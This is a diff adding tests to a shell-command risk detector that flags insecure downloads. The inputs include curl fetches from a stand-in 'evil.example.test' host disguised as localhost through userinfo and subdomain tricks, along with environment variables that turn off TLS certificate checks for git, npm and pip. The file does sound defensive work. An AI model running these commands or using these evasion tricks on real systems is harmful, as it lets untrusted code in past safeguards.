@@ -88,7 +88,21 @@ describe('shellRisks', () => {
     assert.deepEqual(risks('git -c http.sslVerify=false clone https://x.example.test/r'), ['insecure-download: `git` turns off TLS certificate checks (`http.sslVerify=false`)']);
     assert.deepEqual(risks('git clone git://x.example.test/r'), ['insecure-download: `git` fetches over an unencrypted connection: git://x.example.test/r']);
     assert.deepEqual(risks('npm install --registry=http://npm.example.test x'), ['insecure-download: `npm` fetches over an unencrypted connection: http://npm.example.test']);
-    for (const code of ['curl http://localhost:8080/x', 'curl http://127.0.0.1/x', 'wget http://[::1]:3000', 'curl -K config https://x.example.test', 'curl https://x.example.test/http://y']) {
+    assert.deepEqual(risks('curl -o a http://localhost:1@evil.example.test/p'), ['insecure-download: `curl` fetches over an unencrypted connection: http://localhost:1@evil.example.test/p']);
+    assert.deepEqual(risks('curl http://localhost.evil.example.test/p'), ['insecure-download: `curl` fetches over an unencrypted connection: http://localhost.evil.example.test/p']);
+    for (const code of ['curl http://localhost:8080/x', 'curl http://127.0.0.1/x', 'curl http://user@localhost/x', 'curl http://0.0.0.0:9/x', 'wget http://[::1]:3000', 'curl -K config https://x.example.test', 'curl https://x.example.test/http://y']) {
+      assert.deepEqual(risks(code), [], code);
+    }
+  });
+
+  it('finds TLS checks turned off through the command\'s environment', () => {
+    assert.deepEqual(risks('GIT_SSL_NO_VERIFY=true git clone https://x.example.test/r'), ['insecure-download: `git` turns off TLS certificate checks (`GIT_SSL_NO_VERIFY=true`)']);
+    assert.deepEqual(risks('env GIT_SSL_NO_VERIFY=1 git clone https://x.example.test/r'), ['insecure-download: `git` turns off TLS certificate checks (`GIT_SSL_NO_VERIFY=1`)']);
+    assert.deepEqual(risks('NODE_TLS_REJECT_UNAUTHORIZED=0 npm install x'), ['insecure-download: `npm` turns off TLS certificate checks (`NODE_TLS_REJECT_UNAUTHORIZED=0`)']);
+    assert.deepEqual(risks('npm_config_strict_ssl=false npm ci'), ['insecure-download: `npm` turns off TLS certificate checks (`npm_config_strict_ssl=false`)']);
+    assert.deepEqual(risks('PIP_TRUSTED_HOST=pypi.example.test pip install x'), ['insecure-download: `pip` turns off TLS certificate checks (`PIP_TRUSTED_HOST=pypi.example.test`)']);
+    assert.deepEqual(risks('PYTHONHTTPSVERIFY=0 pip install x'), ['insecure-download: `pip` turns off TLS certificate checks (`PYTHONHTTPSVERIFY=0`)']);
+    for (const code of ['GIT_SSL_NO_VERIFY=0 git clone https://x.example.test/r', 'GIT_SSL_NO_VERIFY= git pull', 'NODE_TLS_REJECT_UNAUTHORIZED=1 npm i x', 'NODE_TLS_REJECT_UNAUTHORIZED=0 node app.js', 'echo NODE_TLS_REJECT_UNAUTHORIZED=0 | curl -d @- https://x.example.test']) {
       assert.deepEqual(risks(code), [], code);
     }
   });
